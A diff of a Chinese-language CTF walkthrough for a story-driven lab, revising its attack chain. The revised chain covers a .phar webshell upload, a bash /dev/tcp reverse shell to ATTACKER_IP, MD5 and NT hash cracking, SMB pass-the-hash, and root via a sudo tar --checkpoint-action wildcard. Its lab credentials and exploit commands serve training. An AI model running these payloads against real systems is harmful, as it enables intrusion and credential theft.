@@ -12,40 +12,76 @@
 
 ## 一、FRONTIER
 
-### 1. 立足點：Case File Intake 上傳漏洞
+### 0. 列舉：上傳頁被藏起來，要自己掃出來
 
-`?page=upload` 用 `getimagesize()` 擋非圖片檔，但沒有副檔名白名單、沒有重新命名，`.php` 一樣會被 php-fpm 執行。`getimagesize()` 只檢查檔頭，在合法 GIF 檔頭後面接 PHP payload 就能過檢查：
+`/notes/` 跟 `/uploads/` 的目錄列表都關掉了（nginx `autoindex off`，回 **403**），`accounts.txt`、`todo.txt`、`welcome.txt` 這些檔案仍然可以按名字直接取（`GET /notes/accounts.txt` → 200），只是列不出目錄。Case File Intake 也在一次 finding 後從側欄拿掉了（`$NAV` 不再有它），但 `?page=upload` 這個路由還在（`content.php` 的 `$UNLISTED`）。所以要先把隱藏頁掃出來：
 
 ```bash
-printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.php
-curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/?page=upload"
-curl "http://TARGET:8080/uploads/shell.php?c=id"
+ffuf -w /path/common.txt -u 'http://TARGET:8080/?page=FUZZ' -fs <baseline>   # upload 會冒出來
+# 或直接猜 ?page=upload / ?page=notes&file=accounts.txt
+```
+
+### 1. 立足點：Case File Intake 上傳漏洞（只有 `.phar` 繞得過）
+
+這一輪上傳有一份**副檔名黑名單**：`php php3 php4 php5 php7 php8 phps pht phtml shtml cgi pl py sh htaccess` 全被擋（回「不允許的檔案類型」）。`getimagesize()` 檢查**還在**（純 PHP payload 無圖片檔頭被拒）。但黑名單漏了 `.phar`，而 nginx 的 handler 正好把 `\.(php|phtml|phar)$` 都丟給 php-fpm（fpm 的 `security.limit_extensions` 也放行 `.php .phtml .phar`）——所以唯一同時「繞過黑名單」又「被當 PHP 執行」的副檔名就是 `.phar`。注意 `.phtm`/`.inc`/`.php.jpg` 這類雖然也繞得過黑名單、也能上傳，但 nginx 不會把它們交給 fpm，只會當靜態檔案原樣送出，**不會執行**。
+
+payload 要用合法 GIF 檔頭（`getimagesize()` 只看檔頭）後面接 PHP，存成 `.phar`：
+
+```bash
+printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.phar
+curl -F "file=@shell.phar;type=image/gif" "http://TARGET:8080/?page=upload"
+curl "http://TARGET:8080/uploads/shell.phar?c=id"
 # uid=33(www-data)
 ```
 
 **推理過程**：這個功能之所以值得測，是因為案件卡上（`?page=search`）Okafor/Wren/Farrow 三筆多了其他案件都沒有的 `Internal transfer ref` 欄位——這是玩家自己第一手看到的異常。首頁公告跟 upload 頁本身的文字都講「這是案件結案後唯一還能新增/補正文件的管道」，玩家想知道這三筆案件的原始資料能不能從這裡拿到更多，才會去測這個功能，不是單純「有上傳功能就測」。
 
-拿到 shell 後第一件事：`cat /var/backups/roster/reyes_scratch.txt`（不在 webroot 下，`?page=notes&file=` 的 `basename()` 限制碰不到，只有真的拿到程式碼執行才讀得到）——T. Reyes 自己把整個索引比對過一輪的私人筆記，確認**只有這 3 筆已結案案件帶 `transfer_ref`，其他全部是空的**，第一次得到「突破後才能確認」的故事事實。
+拿到 shell 後第一件事（兩件並行）：
 
-### 2. 帳密推論：`sysadmin` / `admin123`
+```bash
+# (a) 故事回饋：T. Reyes 的私人筆記，不在 webroot 下，LFI 的 basename() 碰不到，只有 RCE 讀得到
+curl "http://TARGET:8080/uploads/shell.phar?c=cat+/var/backups/roster/reyes_scratch.txt"
+# 確認只有這 3 筆已結案案件帶 transfer_ref，其他全空——「突破後才能確認」的第一個故事事實
 
-**不是單一文件直接給的**，要合併兩份文件：
+# (b) 關鍵：讀 webmail 原始碼，拿到帳號密碼的 digest
+curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
+```
 
-- `notes/credential_rotation_status.txt`：`sysadmin` 從沒經過 first-login 輪替，還在用 provisioning 範本的預設值（`devuser`/`deploy` 已標記輪替/停用，死線索——這兩個帳號在系統裡也確實已經不存在了）。
-- `notes/welcome.txt`：一句跟任何特定帳號無關的通用政策——「新帳號的範本預設密碼是 `admin123`」。
+### 2. 破解 webmail 密碼：`sysadmin` / `sierra117`
 
-**推理**：把「哪個帳號沒輪替」（`sysadmin`）跟「範本預設是什麼」（`admin123`）接起來，才是 `sysadmin/admin123`。沒有任何一份文件單獨寫出這組完整帳密。
+`notes/accounts.txt` 只說 `sysadmin` 還在用「字典單字＋幾個數字」的範本預設值（`devuser` 已輪替、`deploy` 已停用，兩條死線索），`welcome.txt` 這一輪連範本預設值都不寫了（「需要的話親自來 Systems 拿」）——**密碼不在任何文件裡**。
+
+真正的密碼存在 `/opt/webmail/webmail.py`（上一步用 webshell 讀出來的）：這一輪 webmail 不再明文比對，改存**無鹽 MD5**：
+
+```python
+USERS = {
+    "sysadmin": "7c6fcedd3e8c1b6e7f52391ed9aaa4d9",   # unsalted md5
+    "devuser":  "09c22362404c714872bd726ab42a6bef",   # 已輪替，死線索
+}
+# 登入檢查：md5(pw) == digest
+```
+
+拿 rockyou + hashcat（MD5 = mode 0）破：
+
+```bash
+echo 7c6fcedd3e8c1b6e7f52391ed9aaa4d9 > h.txt
+hashcat -m 0 -a 0 h.txt rockyou.txt      # 或 john --format=raw-md5
+# 7c6fcedd3e8c1b6e7f52391ed9aaa4d9:sierra117
+```
+
+結果 `sysadmin / sierra117`。這組**只開 webmail**——各主機密碼不再重用（舊版那套「`admin123` 到處通」已經拆開）。`devuser` 那個 digest 不在 rockyou 裡、也用不到（帳號已輪替），別浪費時間。
 
 ### 3. Webmail 登入
 
 ```bash
-curl -c cookie.txt -X POST "http://TARGET:8025/login" --data "user=sysadmin&pass=admin123"
+curl -c cookie.txt -X POST "http://TARGET:8025/login" --data "user=sysadmin&pass=sierra117"
 curl -b cookie.txt "http://TARGET:8025/inbox"
 ```
 
 沒有 `/debug` 環境變數洩漏可以抄捷徑，也沒有繞過登入直接讀信箱的路——讀信箱唯一的路就是上面推出來的密碼。
 
 18 封信裡 7 封跟劇情有關，關鍵的幾封：
+- **"LEDGER Terminal Access"**：先給一個死線索帳號 `svc-relay / R3lay!Access9`（信裡自己就說「不存在、別找」），但同一封信接著給出真正可用的一組——SYS-4419 把 gateway 的 SSH 認證跟 ROSTER 拆開之後，RELAY 上共用的值班登入被重設成 `sysadmin / Ldgr-Duty#4471`（跟 webmail 的 `sierra117` 不是同一組）。這是進 RELAY 的鑰匙。
 - `root/S3cretDB!2024`（LEDGER sandbox DB，跟後面 RELAY 的 MariaDB root 密碼互相印證）
 - 巢狀引言的多部門工單串，N. Okafor（Records，temp. migration support）當下就抱怨過 `transfer_ref` 對不起來、被上級用「已知的 migration artifact」打發——這是 N. Okafor 這個名字第一次出現在玩家眼前，也是 LONGSHORE 身分鏈的第一環（見下方附錄）。
 - 兩封殖民地行政單位（Dumont / Brandt）分別追問 Okafor、Wren 案子的公文，都被 Records 用幾乎一樣的公式化語言打發，且都提到「不是第一次問了」。
@@ -65,10 +101,10 @@ curl -b cookie.txt "http://TARGET:8025/inbox"
 FRONTIER shell 只是一次性 webshell，要先升級成互動式 shell 才能用密碼登入 SSH：
 
 ```bash
-curl "http://TARGET:8080/uploads/shell.php?c=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
+curl "http://TARGET:8080/uploads/shell.phar?c=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%261'"
 # 攻擊機這邊先起 listener：nc -lvnp 4444
 python3 -c 'import pty; pty.spawn("/bin/bash")'   # 升級成真正的 TTY，否則 ssh 密碼提示打不進去
-ssh sysadmin@172.20.1.12   # 密碼 admin123
+ssh sysadmin@172.20.1.12   # 密碼 Ldgr-Duty#4471（webmail 收件匣 SYS-4419 那封信給的，不是 webmail 的 sierra117）
 ```
 
 relay 沒有映射任何 host port，但跟 frontier 在同一個 dmz 網段（172.20.1.0/24），container 間互通，不需要額外設定。
@@ -103,12 +139,27 @@ mariadb -h 127.0.0.1 -u root -p'S3cretDB!2024' --skip-ssl ledger
 
 ```sql
 SELECT * FROM service_accounts;
--- CAIRN Fileshare 帳密（跟 sysadmin/admin123 一樣，密碼重用印證）
--- backup/backup，"Gateway Maintenance SSH"，relay.internal —— 這是獨立的第二條密碼發現管道，
---   跟 sysadmin 的密碼重用是完全不同的兩件事，不是同一份文件重複重用
+-- CAIRN Fileshare / sysadmin / cairn.internal —— 密碼欄存的是 NT hash 094a00b344f30bd97254e4626887f893，
+--   不是明文（稽核後 plaintext 不再留在這裡），備註寫「crack 它，或 pass-the-hash」。見第七步破解。
+-- Gateway Maintenance SSH / backup / bkp_9Vq2-Lr7Tz / relay.internal —— 一組明文的次要 SSH 帳密
+--   （獨立的第二條路徑，不是主線必經）。注意 backup 的密碼已不再是 backup/backup。
 SELECT * FROM dependent_case_index;  -- 更多背景案件（含 Samuel Voight）
 SELECT * FROM system_migration_log;  -- 第一次點名 ONI Section III / Cmdr. Petrov
 ```
+
+### 5b. 破解 SMB 密碼 / pass-the-hash：`sysadmin` / `microfilm`（NT hash 來自上面 `service_accounts`）
+
+`service_accounts` 的 CAIRN Fileshare 那列存的是 archive passdb 裡的 **NT hash**，不是明文。兩條路都行：
+
+```bash
+# (a) 破解
+echo 094a00b344f30bd97254e4626887f893 > nt.txt
+hashcat -m 1000 -a 0 nt.txt rockyou.txt      # 094a...:microfilm
+# (b) 不破直接 pass-the-hash（archive 還開著 NTLM/SMBv1）
+smbclient //cairn.internal/confidential -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 ...
+```
+
+這組 SMB 密碼（`microfilm`）跟 webmail（`sierra117`）、RELAY SSH（`Ldgr-Duty#4471`）三者各不相同——各主機一組，不能靠重用跳步。
 
 `system_migration_log` 裡還有一筆 2540 年 Records Compliance Office 的正式結案回應：「查過了，是批次匯入的假影，沒有異常」。
 
@@ -127,7 +178,7 @@ cat /etc/ledger/sync.conf
 # administrator / Records!Access99  ← CAIRN Records Terminal 帳密
 ```
 
-這組帳密跟 `service_accounts` 是兩條刻意分開的發現管道：`service_accounts` 只給 CAIRN Fileshare（密碼重用印證），CAIRN Records Terminal 的帳密要另外在檔案系統裡找，不是同一份文件重複重用。
+這組帳密跟 `service_accounts` 是兩條刻意分開的發現管道：`service_accounts` 只給 CAIRN Fileshare（而且是 NT hash，要破或 PtH，見 5b），CAIRN Records Terminal 的帳密要另外在檔案系統裡找，不是同一份文件重複重用。
 
 ---
 
@@ -150,11 +201,13 @@ ssh -R 1080 <攻擊機帳號>@ATTACKER_IP -N
 ### 7. SMB 列分享
 
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%admin123 -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
 # public / confidential / backups
+# （不破密碼也行，直接 pass-the-hash）：
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 -m NT1
 ```
 
-`-m NT1` 是必要的：archive 的 `smb.conf` 刻意設成 `server min protocol = NT1`（允許 SMBv1），不加這個 flag，現代 smbclient 預設協商不到。
+密碼 `microfilm`（或 NT hash `094a…`）是第 5b 步從 relay DB 破出來/取得的，**不是** webmail 或 SSH 那兩組。`-m NT1` 是必要的：archive 的 `smb.conf` 刻意設成 `server min protocol = NT1`（允許 SMBv1），不加這個 flag，現代 smbclient 預設協商不到（新版 client 若報 `NT_STATUS_INVALID_PARAMETER_MIX`，改用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`，效果相同）。
 
 ### 8. public（guest，免密碼）
 
@@ -167,7 +220,7 @@ proxychains4 smbclient //cairn.internal/public -U guest% -m NT1 -c "ls"
 ### 9. confidential（`valid users = sysadmin`）
 
 ```bash
-proxychains4 smbclient //cairn.internal/confidential -U sysadmin%admin123 -m NT1 \
+proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm -m NT1 \
   -c "get acquisition_directive_excerpt.txt; get cairn_access_log_extract.txt; \
       get spartan_designation_crosscheck.txt; get cairn_backup_key"
 ```
@@ -184,7 +237,7 @@ chmod 600 cairn_backup_key
 proxychains4 ssh -i cairn_backup_key sysadmin@cairn.internal
 ```
 
-archive 的 sshd 被獨立加固過：`PasswordAuthentication no`，`sysadmin/admin123` 對 SSH 完全無效（`Permission denied (publickey)`），Samba 不受影響、繼續吃這組密碼——這是刻意設計，逼玩家不能單純密碼重用就跳過拿 key 的步驟。
+archive 的 sshd 被獨立加固過：`PasswordAuthentication no`，連 SMB 的 `microfilm` 對這台 SSH 也完全無效（`Permission denied (publickey)`），Samba 不受影響、繼續吃 `microfilm`——這是刻意設計，逼玩家一定要先進 SMB confidential 拿到這把 key，不能靠任何密碼跳過。
 
 ### 11. backups（guest，操作失誤留下的東西）
 
@@ -270,32 +323,28 @@ proxychains4 curl -b cairn_cookies.txt cairn.internal:8080/records/101
 
 root 文件裡 Petrov 自己也講了同一件事：他讀過三份、順序都讀過不只一次，**也沒有打算再寫第四個版本**。這不是遊戲偷懶不給答案——是誠實反映「有些事在現有證據下就是查不出來」。**這裡沒有正確答案，接受它本來就沒有乾淨答案，就是正確的結論。**
 
-### 13. 本機提權（PATH hijack via cron）
+### 13. 本機提權（sudo tar 萬用字元注入，GTFOBins）
+
+沒有 cron、沒有 PATH hijack、沒有 world-writable 腳本（舊的 `/opt/staging` + `healthcheck.sh` 那條已經移除）。這一輪的提權是一條**看起來很窄、實際上破掉的 sudo 規則**：
 
 ```bash
-cat /etc/crontab
-# PATH=/opt/staging:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
-# * * * * * root /opt/healthcheck.sh
-
-ls -la /opt/healthcheck.sh        # -rwxr-x--- root release（讀得到寫不到）
-cat /opt/healthcheck.sh
-# logtool "Health check: $(date)" >> /var/log/health.log   ← 呼叫的 logtool 沒寫絕對路徑
-
-id sysadmin                       # sysadmin 是 release 群組成員
-ls -la /opt/staging               # drwxrwxr-x root release  ← release 群組可寫
-
-cat > /opt/staging/logtool << 'EOF'
-#!/bin/bash
-cp /bin/bash /tmp/rootbash
-chmod u+s /tmp/rootbash
-EOF
-chmod +x /opt/staging/logtool
-# 等 root cron 在 60 秒內執行
-/tmp/rootbash -p
-# euid=0(root)
+sudo -l
+# (root) NOPASSWD: /usr/bin/tar -czf /var/backups/cairn/records-*.tgz /srv/share/*
 ```
 
-**推理過程**：root crontab 的 `PATH=` 把 `/opt/staging` 排在系統目錄**前面**，`/opt/healthcheck.sh` 內部呼叫的 `logtool` 沒有寫絕對路徑，而 `sysadmin` 剛好是 `release` 群組成員、`/opt/staging` 對這個群組可寫——把一個叫 `logtool` 的檔案放進 `/opt/staging`，root 的 cron 下一分鐘內就會用 root 身份執行它。這是幾步 enumeration 串起來的鏈（讀 crontab → 讀腳本 → 看 `id` → 看目錄權限），不是單一 misconfig。
+操作者把 binary（`/usr/bin/tar`）、flag（`-czf`）、輸出路徑、來源都釘死了，但用了 sudoers 的萬用字元 `*`。sudoers 的 `*` 會匹配任何東西、**連空白都算**——所以可以在 `/srv/share/...` 後面再塞額外的 tar 選項，它們會被當成同一條被允許的指令跑。tar 有 `--checkpoint` + `--checkpoint-action=exec=` 可以執行任意指令（GTFOBins「tar」條目）：
+
+```bash
+cd /tmp
+printf '#!/bin/sh\ncp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash\n' > x.sh
+chmod +x x.sh
+cd /srv/share
+sudo /usr/bin/tar -czf /var/backups/cairn/records-x.tgz /srv/share/public \
+     --checkpoint=1 --checkpoint-action=exec=/tmp/x.sh
+/tmp/rootbash -p        # euid=0(root)
+```
+
+**推理過程**：`sudo -l` 看到規則 → 認出來源跟壓縮檔名都是 sudoers glob、而 glob 裡的 `*` 不限制後面還能接什麼 → 想到 tar 本身就是 GTFOBins 上典型的「有額外選項就能 RCE」的 binary（`--checkpoint-action` / `--to-command` / `--use-compress-program` 都行）→ 在被允許的參數後面掛上一個會跑 root 身份的 payload。考驗的是「看懂一條窄 sudo 規則為什麼其實不窄」，不是找 world-writable 檔案。
 
 ### 14. 最終文件
 
@@ -327,10 +376,14 @@ cat /root/cairn_disposition_review.txt
 
 ## 帳密總表
 
+各主機密碼已**不再重用**，webmail／SSH／SMB 各一組，而且 webmail 跟 SMB 都不是明文給的、要破。
+
 | 帳密 | 用途 | 發現管道 |
 |---|---|---|
-| `sysadmin` / `admin123` | webmail 登入、relay SSH、archive SMB | frontier `credential_rotation_status.txt`（誰沒輪替）+ `welcome.txt`（範本預設值是什麼），兩份文件合起來才是完整答案 |
-| `root` / `S3cretDB!2024` | relay MariaDB | frontier webmail 收件匣第二封信；跟 relay `service_accounts` 表互相印證 |
-| `backup` / `backup` | relay 「Gateway Maintenance SSH」（獨立的次要路徑） | relay MariaDB `service_accounts` 表 |
+| `sysadmin` / `sierra117` | webmail 登入（僅此） | 上傳 `.phar` 拿 webshell → `cat /opt/webmail/webmail.py` 取得無鹽 MD5 `7c6fced…` → `hashcat -m 0` rockyou 破出。文件完全不寫明文。 |
+| `sysadmin` / `Ldgr-Duty#4471` | relay SSH | frontier webmail 收件匣 "LEDGER Terminal Access"（SYS-4419）那封信 |
+| `root` / `S3cretDB!2024` | relay MariaDB | frontier webmail 收件匣另一封；跟 relay `service_accounts` 互相印證 |
+| `backup` / `bkp_9Vq2-Lr7Tz` | relay 「Gateway Maintenance SSH」（獨立的次要路徑） | relay MariaDB `service_accounts` 表（明文） |
 | `administrator` / `Records!Access99` | CAIRN Records Terminal | relay 檔案系統 `/etc/ledger/sync.conf` |
-| `cairn_backup_key`（RSA 私鑰，非帳密） | archive 本機 SSH（唯一路徑，密碼認證被關掉了） | archive SMB confidential share |
+| `sysadmin` / `microfilm`（NT `094a00b344f30bd97254e4626887f893`） | archive SMB（僅此） | relay `service_accounts` 的 CAIRN Fileshare 列存的是 NT hash → `hashcat -m 1000` 破出 `microfilm`，或直接 pass-the-hash（`--pw-nt-hash`） |
+| `cairn_backup_key`（RSA 私鑰，非帳密） | archive 本機 SSH（唯一路徑，密碼認證被關掉了；`microfilm` 對 SSH 無效） | archive SMB confidential share |
